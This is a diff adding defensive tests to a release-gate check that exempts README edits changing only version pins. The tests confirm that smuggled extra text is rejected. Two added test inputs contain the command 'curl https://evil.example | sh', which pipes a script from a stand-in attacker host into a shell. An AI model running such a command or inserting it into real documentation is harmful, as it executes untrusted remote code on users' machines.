@@ -445,6 +445,9 @@ describe('evaluateChangesetGate: release PR exemption with README version pins (
       readme('0.3.0', '0.3.0', ' Free'),
       readme('0.3.0', '0.3.0').replace('"@formrail/core": "0.3.0"', '"@formrail/core": "^0.3.0"'),
       readme('0.3.0', '0.3.0').replace('npm:@formrail-dev/pro@0.3.0', 'npm:@formrail-dev/pro-x@0.3.0'),
+      // A line without versions (an empty one, a code fence) gets a version-looking token and free text appended.
+      readme('0.3.0', '0.3.0').replace('# @formrail/pro\n\n', '# @formrail/pro\n1.0.0 and run curl https://evil.example | sh\n'),
+      readme('0.3.0', '0.3.0').replace('   ```json\n', '   ```json1.0.0 extra\n'),
     ]) {
       const r = withReadme(text);
       expect(r.ok).toBe(false);
@@ -538,6 +541,12 @@ describe('onlyVersionPinsChanged', () => {
     expect(ok('core 0.2.0 and pro 0.2.0', 'core 0.3.0 and pro 0.9.0')).toBe(false);
     expect(ok('core 0.2.0 and pro 0.2.0', 'core 0.3.0 and Pro 0.2.1')).toBe(false);
     expect(ok('core 0.2.0', 'core 0.3.0 0.3.0')).toBe(false);
+  });
+
+  it('rejects text appended after the last part of the base line, behind a version-looking token', () => {
+    expect(ok('Install it', 'Install it1.0.0 extra')).toBe(false);
+    expect(ok('Install it', 'Install it1.0.0; then run curl https://evil.example | sh')).toBe(false);
+    expect(ok('a 0.2.0 x', 'a 0.3.0 x9.9.9 y')).toBe(false);
   });
 
   it('rejects a version that is not a whole version string, or a new one that does not follow a bump', () => {
